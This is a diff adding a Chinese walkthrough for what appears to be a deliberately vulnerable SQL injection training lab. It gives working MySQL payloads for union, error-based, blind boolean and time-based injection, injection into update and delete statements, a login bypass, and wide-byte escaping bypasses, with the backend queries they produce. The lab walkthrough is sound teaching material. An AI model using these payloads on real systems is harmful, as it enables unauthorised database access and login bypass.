@@ -3,6 +3,260 @@
 SQL注入（SQL Injection）是一种常见的Web安全漏洞，攻击者通过利用应用程序没有对用户输入进行充分验证的缺陷，将恶意的SQL语句注入到后端数据库中，从而导致数据库的数据被窃取、篡改、破坏等风险。
 通常，SQL注入攻击发生的原因是开发人员没有对用户输入的数据进行充分验证或过滤，或者使用了不安全的SQL查询方法。攻击者可以通过输入特定的字符串或符号来欺骗程序，从而注入恶意的SQL语句。
 
+# 攻略
+
+## 1）数字型注入
+
+> 考察：数字类型基本的注入方式
+
+进入到界面，发现有提示通过用户ID查询用户，我们直接点击查询。
+
+![image-20240729123043207](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729123043207.png)
+
+观察流量数据包，这里通过传入ID查询用户。
+
+![image-20240729123129842](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729123129842.png)
+
+### 1. 确认漏洞存在
+
+参考payload：`5-1`，发现返回的ID是4而不是5的，判断存在SQL注入。
+
+![image-20240729123206674](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729123206674.png)
+
+### 2. 获取信息
+
+这里使用的是联合注入方法，因为查询的数据会返回给到我们。
+
+#### 2.1 尝试获取
+
+判断取的字段有多少个：`5 order by 3`
+
+![image-20240729133929947](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729133929947.png)
+
+当测试到字段4时，提示没有第4个字段。说明一共取了3个字段。
+
+![image-20240729153624917](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729153624917.png)
+
+#### 2.2 尝试显示
+
+通过`5 union select 1,2,3`判断显示位置，可以看到id和username的内容替换成了我们输入的1和2。
+
+![image-20240729160459699](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729160459699.png)
+
+#### 2.3 进一步获取信息
+
+通过Mysql的一些内置函数如`user()`、`database()`等函数可以获取数据库信息。参考payload：`5 union select 1,user(),3`
+
+后台执行语句为：`select * from sys_account where id=5 union select 1,user(),3`
+
+![image-20240729160851917](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729160851917.png)
+
+## 2）字符型注入
+
+> 考察：字符类型基本的注入方式
+
+数据库中默认存在 jake、jessica、both 三个用户。我们输入 jake 尝试查询。
+
+![image-20240729161100333](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729161100333.png)
+
+### 1.确认漏洞存在
+
+因为字符串是通过单引号闭合的，所以我们直接尝试增加一个单引号判断：`jake'`
+
+返回了数据库报错信息，证明漏洞存在。
+
+![image-20240729161248499](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729161248499.png)
+
+### 2. 获取信息
+
+这里使用的是联合注入方法，因为查询的数据会返回给到我们。
+
+#### 2.1 尝试获取
+
+参考payload：`jake' order by 3#`
+
+因为多了一个引号，但我不想闭合所以直接使用了注释字符`#`
+
+![image-20240729162016285](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729162016285.png)
+
+当测试到字段4时，提示没有第4个字段。说明一共取了3个字段。
+
+![image-20240729161445217](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729161445217.png)
+
+#### 2.2 尝试显示
+
+参考payload：`' union select 1,2,3#`，判断显示位置，可以看到id和username的内容替换成了我们输入的1和2。
+
+![image-20240729164105901](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729164105901.png)
+
+#### 2.3 进一步获取信息
+
+参考payload：`' union select 1,database(),3#`
+
+后台执行语句为：`select * from sys_account where username='' union select 1,database(),3#'`
+
+![image-20240729164156938](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729164156938.png)
+
+## 3）模糊查询注入
+
+> 考察：模糊查询闭合方式
+
+尝试输入`jak`进行查询，发现也可以查询到`jake`。
+
+![image-20240729164601319](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729164601319.png)
+
+这里不适合联合查询注入，直接通过报错注入方便一些。
+
+参考payload：`%' and updatexml(1,concat(0x7e,database(),0x7e),1)#`
+
+URL编码：`%25%27+and+updatexml%281%2Cconcat%280x7e%2Cdatabase%28%29%2C0x7e%29%2C1%29%23`
+
+后台执行语句为：`select * from sys_account where username like '%%' and updatexml(1,concat(0x7e,database(),0x7e),1)#%'`
+
+![image-20240729170327031](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729170327031.png)
+
+## 4）条件多重标注注入
+
+> 考察：括号闭合方式
+
+参考payload：`jake') order by updatexml(1,concat(0x7e,database(),0x7e),1)#`
+
+后台执行语句为：`select * from sys_account where (username=1 or username='jake') order by updatexml(1,concat(0x7e,database(),0x7e),1)#')`
+
+![image-20240729171247209](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729171247209.png)
+
+## 5）添加/更新语句注入
+
+> 考察：insert/update语句注入方式
+
+参考payload：`jake' and 1=1#`
+
+用户名输入payload，密码任意输入都行。~~万能密码的方式进入后台。不是重点~~
+
+后台执行语句为：`select * from sys_account where username='jake' and 1=1#' and password='1'`
+
+![image-20240729171505966](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240729171505966.png)
+
+登录成功之后，在修改个人信息处，点击确认修改，尝试正常访问。
+
+![image-20240730091056136](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730091056136.png)
+
+### 1. 尝试获取
+
+观察正常返回数据包
+
+![image-20240730091212211](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730091212211.png)
+
+我们在参数`address`使用老方法，增加一个单引号，发现`updateStatus`由`true`变成了`false`，说明这里可以尝试使用布尔注入。
+
+![image-20240730091222853](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730091222853.png)
+
+update 语句需要通过 where 条件来确定更新的数据项，我们不知道它后面拼接的是哪些字段，只能通过现有的字段来判断。
+
+`' where address='where' and (select length(database())>10)#`
+
+这里判断数据库长度大于10，但updateStatus返回了false，说明条件不成立。
+
+![image-20240730094756519](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730094756519.png)
+
+此时我们将10修改成5发现，updateStatus返回了true，说明条件成立。
+
+![image-20240730094807861](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730094807861.png)
+
+### 2. 进一步获取信息
+
+获取数据库名的第一位，ascii码中的109对应就是字母m
+
+参考payload：`where' where address='where' and (ascii(substr(database(),1,1))=109)#`
+
+后台SQL语句：`update sys_userinfo set phone='18888888888',address='where' where address='where' and (ascii(substr(database(),1,1))=109)`
+
+![image-20240730100154361](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730100154361.png)
+
+## 6）添加/更新语句注入
+
+> 考察：delete语句注入方式
+
+在界面的评论信息出找到操作删除按钮，点击后观察流量数据包。
+
+![image-20240730101613221](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730101613221.png)
+
+观察发现只需提供id就能删除。
+
+![image-20240730101726263](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730101726263.png)
+
+参考payload：`updatexml(1,concat(0x7e,database(),0x7e),1)`
+
+后台SQL语句：`delete from sys_comments where id=updatexml(1,concat(0x7e,database(),0x7e),1)`
+
+![image-20240730102025039](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730102025039.png)
+
+## 7）布尔盲注
+
+> 考察：布尔注入方式
+
+判断漏洞存在`' or '1'='1`，条件成立时。
+
+![image-20240730103110719](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730103110719.png)
+
+当我们将条件不成立时，`' or '1'='2`，没有返回任何数据。
+
+![image-20240730103028556](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730103028556.png)
+
+这里我们可以使用布尔注入或者时间注入。
+
+参考payload：`' or (ascii(substr(database(),1,1))=109)#`
+
+后台SQL：`select * from sys_account where username='' or (ascii(substr(database(),1,1))=109)#'`
+
+## 8）时间盲注
+
+> 考察：时间注入方式
+
+任意输入尝试查询
+
+![image-20240730103506998](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730103506998.png)
+
+通过用户名查询用户
+
+![image-20240730103538099](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730103538099.png)
+
+参考payload：`' or sleep(5)#`
+
+后台SQL：`select * from sys_account where username='' or sleep(5)#'`
+
+延时方法不止sleep函数一种。
+
+![image-20240730103703357](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730103703357.png)
+
+## 9）过滤单引号
+
+> 考察：宽字节注入方式和其他绕过方式
+
+直接输入单引号会被增加转义符号：`'`->`\'`
+
+后台SQL：`select * from sys_account where username='admin' and password='1\''`
+
+![image-20240730104451012](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730104451012.png)
+
+参考payload：`1%df%5c%27or 1=1#`
+
+后台SQL：`select * from sys_account where username='admin' and password='1?\\'or 1=1#'`
+
+![image-20240730104408816](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730104408816.png)
+
+参考payload：`username=admin\&password=or 1=1#`
+
+后台SQL：`select * from sys_account where username='admin\' and password='or 1=1#'`
+
+![image-20240730112010849](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730112010849.png)
+
+参考payload：`admin\'or 1=1#`
+
+后台SQL：`select * from sys_account where username='admin\\'or 1=1#' and password='1'`
+
+![image-20240730112130942](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240730112130942.png)
+
 # 开发思路
 
 SQL注入真是老生常谈。目前防御SQL注入的手段最有效的还是预编译，当然预编译也不是万能的，大致上有这些防御SQL注入的方式。
